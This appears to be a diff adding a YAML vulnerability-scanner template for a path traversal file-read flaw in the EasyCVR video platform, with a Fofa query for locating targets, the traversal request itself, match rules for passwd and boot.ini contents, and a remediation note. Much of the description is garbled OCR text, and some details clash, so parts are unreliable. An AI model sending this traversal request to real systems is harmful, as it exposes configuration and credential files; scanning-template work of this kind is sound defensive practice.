@@ -1,0 +1,126 @@
+Id:
+VulnIde: 'vuln-Tss-20722'
+Name: 'EasyCVR taillog存在任意文件读取漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/taillog/logs/..%5Ceasycvr.ini'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: 'OCR 语料请求（图片识别，可能有误差）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 40
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】EasyCVR taillog存在任意文件读取漏洞
+  【文章摘要】Fofa语法app=&quot;EasyCVR-视频管理平台&quot;漏洞POCGET /taillog/logs/..%5Ceasycvr.ini HTTP/1.1响应代码特征200响应内容特征
+  【文章关键词】EasyCVR taillog存在任意文件读取漏洞
+  
+  【复现要点（OCR 语料节选，联合文章上下文判读）】
+  --- img 1743652669266852.png ---
+  精求
+  响应
+  美化
+  Raw
+  Hex
+  In
+  三
+  美化
+  Raw
+  Hex
+  页面渲染
+  in
+  GET/taillog/logs/..%5Ceasycvr.ini HTTP/2
+  1HTTP/2 200 0K
+  Host:
+  2Access-Control-Allow-Credentials:true
+  Cache-Control:max-age=0
+  3Access-Control-Allow-Headers:Origin,Content-Type,Content-Length,
+  Sec-Ch-Ua:"Chromium":v="130"， "Google Chrome":v="130",
+  Accept-Encoding，X-CSRF-Token,Token,Timeout
+  4 Access-Contro1-A11ow-Methods: GET,POST,PUT,PATCH,DELETE,HEAD,OPTIONS
+  Sec-Ch-Ua-Mobile:?0
+  5Access-Control-Allow-0rigin:*
+  Sec-Ch-Ua-Platform:"Windows"
+  
+  【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+  【语料来源】xsssql 图片 OCR（xsssql/aid-42462）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=142462
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: EasyCVR taillog存在任意文件读取漏洞
+    Description: |
+      【语料描述】EasyCVR taillog存在任意文件读取漏洞
+      【文章摘要】Fofa语法app=&quot;EasyCVR-视频管理平台&quot;漏洞POCGET /taillog/logs/..%5Ceasycvr.ini HTTP/1.1响应代码特征200响应内容特征
+      【文章关键词】EasyCVR taillog存在任意文件读取漏洞
+      
+      【复现要点（OCR 语料节选，联合文章上下文判读）】
+      --- img 1743652669266852.png ---
+      精求
+      响应
+      美化
+      Raw
+      Hex
+      In
+      三
+      美化
+      Raw
+      Hex
+      页面渲染
+      in
+      GET/taillog/logs/..%5Ceasycvr.ini HTTP/2
+      1HTTP/2 200 0K
+      Host:
+      2Access-Control-Allow-Credentials:true
+      Cache-Control:max-age=0
+      3Access-Control-Allow-Headers:Origin,Content-Type,Content-Length,
+      Sec-Ch-Ua:"Chromium":v="130"， "Google Chrome":v="130",
+      Accept-Encoding，X-CSRF-Token,Token,Timeout
+      4 Access-Contro1-A11ow-Methods: GET,POST,PUT,PATCH,DELETE,HEAD,OPTIONS
+      Sec-Ch-Ua-Mobile:?0
+      5Access-Control-Allow-0rigin:*
+      Sec-Ch-Ua-Platform:"Windows"
+      
+      【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+      【语料来源】xsssql 图片 OCR（xsssql/aid-42462）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-42462, OCR)
+    Description: |
+      [Corpus-OCR] Arbitrary File Read / Path Traversal (xsssql aid-42462). Probe request and match features are recovered via OCR from corpus screenshots; OCR errors are possible, treat results as low-confidence.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
